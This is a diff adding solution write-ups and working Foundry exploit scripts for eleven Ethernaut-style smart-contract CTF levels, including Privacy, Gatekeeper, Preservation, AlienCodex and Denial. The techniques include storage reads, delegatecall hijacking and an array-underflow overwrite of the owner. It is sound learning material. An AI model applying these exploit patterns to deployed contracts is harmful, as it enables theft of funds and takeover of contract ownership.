@@ -371,11 +371,38 @@ function run() external {
 
 /*
 Exploit logic:
-
+The Elevator contract calls isLastFloor() twice without verifying that
+both calls return the same result. We deploy a helper contract that returns
+false on the first call and true on the second call. This allows the floor
+to be updated and top to become true.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    Elevator public elevator;
+    
+    constructor(Elevator _elevator) public{
+        elevator = _elevator;
+    }
+    
+    function attack(uint256 floor) external{
+        elevator.goTo(floor);
+    }
+    
+    function isLastFloor(uint256 floor) external returns (bool){
+        return elevator.floor() == floor;
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract(elevatorInstance);
+    helper.attack(10);
+    
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -384,11 +411,22 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We inspect the contract's storage layout and identify that data[2] is stored
+in slot 5. Although the data array is private, its contents can still be read
+directly from blockchain storage. We retrieve slot 5 using vm.load(), convert
+the value to bytes16, and pass it to unlock() to set locked to false.
 
 Platform exploit snippet:
 
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
 
+    bytes32 value = vm.load(address(privacyInstance),bytes32(uint256(5)));
+    bytes16 key = bytes16(value);
+    privacyInstance.unlock(key);
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -397,11 +435,45 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We deploy a helper contract to satisfy gateOne because msg.sender differs
+from tx.origin. We construct a gate key that satisfies gateThree using the
+lower 16 bits of tx.origin. For gateTwo, we iterate through different gas
+amounts until gasleft() is divisible by 8191. Once all three gates pass,
+the entrant is set to tx.origin.
 
 Platform exploit snippet:
 
+contract HelperContract {
+    GatekeeperOne public gateKeeper;
 
+    constructor(GatekeeperOne _gateKeeper) public {
+        gateKeeper = _gateKeeper;
+    }
+
+    function attack() external {
+        bytes8 key = bytes8(
+            (uint64(0x12345678) << 32) |
+            uint64(uint16(uint160(tx.origin)))
+        );
+
+        for (uint256 i = 0; i < 8191; i++) {
+            address(gateKeeper).call{
+                gas: 8191 * 3 + i
+            }(
+                abi.encodeWithSignature("enter(bytes8)", key)
+            );
+        }
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract(gateKeeperInstance);
+    helper.attack();
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -410,11 +482,33 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We deploy a helper contract and call enter() from its constructor.
+During construction, the helper contract has no deployed runtime bytecode,
+so extcodesize(caller()) returns 0 and gate two passes.
+We calculate the gate key using the helper contract's address and XOR it
+with the maximum uint64 value to satisfy gate three. Gate one passes because
+msg.sender is the helper contract while tx.origin is the player.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    constructor(GatekeeperTwo gatekeeperTwo){
+        uint64 a = uint64(
+            bytes8(keccak256(abi.encodePacked(address(this))))
+        );
+        bytes8 gateKey = bytes8(a ^ type(uint64).max);
+        gatekeeperTwo.enter(gateKey);
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract(gatekeeperTwoInstance);
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -423,11 +517,38 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+The transfer() function has a timelock restriction, but transferFrom()
+does not. We approve the helper contract to spend all our tokens and
+then use transferFrom() through the helper to move them into its address.
+This bypasses the timelock restriction and transfers all player tokens
+before the lock expires.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    NaughtCoin naughtCoin;
+    
+    constructor(NaughtCoin _naughtCoin) public{
+        naughtCoin = _naughtCoin;
+    }
+    
+    function receiveToken(uint256 amount) external{
+        naughtCoin.transferFrom(msg.sender, address(this), amount);
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract(naughtCoinInstance);
+    
+    uint256 amount = naughtCoinInstance.totalSupply();
+    naughtCoinInstance.approve(address(helper), amount);
+    helper.receiveToken(amount);
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -436,11 +557,41 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+The Preservation contract uses delegatecall to execute the library's
+setTime() function, which modifies Preservation's own storage.
+We deploy a helper contract with a matching storage layout. In the first
+call, we overwrite timeZone1Library (slot 0) with the helper's address.
+In the second call, our helper's setTime() function executes through
+delegatecall and overwrites owner (slot 2) with the player's address.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    address public timeZone1Library;
+    address public timeZone2Library;
+    address public owner;
+    
+    address public player;
+    constructor() public {
+        player = msg.sender;
+    }
+    
+    function setTime(uint256 time) external {
+        owner = address(uint160(time));
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract();
+    
+    preservationInstance.setFirstTime(uint256(uint160(address(helper))));
+    preservationInstance.setFirstTime(uint256(uint160(helper.player())));
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -449,11 +600,25 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+Recovery deploys a SimpleToken contract but does not store its address.
+We calculate the token address using the CREATE address formula, based
+on the Recovery contract's address and its deployment nonce.
+Since the player is the owner of the generated token, we call destroy()
+and send the ETH held by the token to the player's address.
 
 Platform exploit snippet:
 
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
 
+        address tokenAddress= address(uint160(uint256(keccak256(
+            abi.encodePacked(bytes1(0xd6), bytes1(0x94), address(recoveryInstance), bytes1(uint8(1)))
+        ))));
+        SimpleToken token = SimpleToken(tokenAddress);
+        token.destroy(payable(token.owner()));
+    
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -462,11 +627,27 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We deploy a solver contract using raw EVM bytecode instead of Solidity.
+The creation bytecode copies the last 10 bytes (runtime bytecode) into
+memory and returns them as the deployed contract's code.
+The runtime bytecode stores 42 in memory and returns 32 bytes, satisfying
+the uint256 return requirement while keeping the runtime code within the
+10-byte limit. Finally, we register the deployed solver using setSolver().
 
 Platform exploit snippet:
 
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
 
+    bytes memory creationCode = hex"600a600c600039600a6000f3602a60005260206000f3";
+    address solver;
+    assembly {
+        solver := create(0, add(creationCode, 0x20), mload(creationCode))
+    }
+    magicNumberInstance.setSolver(solver);
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -475,11 +656,31 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We first call makeContact() to enable access to the codex functions.
+Then retract() decreases the array length from zero, causing an integer
+underflow and setting its length to the maximum uint256 value.
+We calculate the starting storage slot of the codex array using keccak256
+and derive an index that wraps around to storage slot 0, where owner is stored.
+Finally, we use revise() to write the player's address into that slot,
+overwriting the original owner.
 
 Platform exploit snippet:
 
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
 
+    alienCodexInstance.retract();
+
+    uint256 arrayStart = uint256(keccak256(abi.encode(uint256(1))));
+    uint256 index = uint256(0) - arrayStart;
+
+    address playerAddress = vm.addr(PLAYER_PRIVATE_KEY);
+    bytes32 player = bytes32(uint256(uint160(playerAddress)));
+
+    alienCodexInstance.revise(index, player);
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -488,11 +689,33 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+We deploy a helper contract whose receive() function contains an infinite
+loop. We register it as the withdrawal partner.
+When Denial calls the partner during withdraw(), the helper consumes
+the available gas until the call runs out of gas. Since the remaining
+gas is insufficient to complete the owner's payment, the withdrawal
+transaction reverts.
+This prevents the owner from successfully withdrawing ETH.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    receive() external payable {
+        while (true) {
+        }
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract();
+    
+    denialInstance.setWithdrawPartner(address(helper));
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
@@ -501,11 +724,44 @@ Platform exploit snippet:
 
 /*
 Exploit logic:
-
+The Shop contract calls the buyer's price() function twice.
+Our helper returns the original price (100) during the first call,
+so the purchase condition passes.
+The Shop then sets isSold to true. During the second call, our helper
+detects this state change and returns 0, causing the Shop to update
+the final price to zero.
 
 Platform exploit snippet:
 
+contract HelperContract {
 
+    Shop public shop;
+    
+    constructor(Shop _shop) public{
+        shop = _shop;
+    }
+    
+    function price() external view returns (uint256){
+        if(!shop.isSold()){
+            return shop.price();
+        }else{
+            return 0; 
+        }    
+    }
+    
+    function attack() external{
+        shop.buy();
+    }
+}
+
+function run() external {
+    vm.startBroadcast(PLAYER_PRIVATE_KEY);
+
+    HelperContract helper = new HelperContract(shopInstance);
+    helper.attack();
+
+    vm.stopBroadcast();
+}
 */
 
 // ==================================================
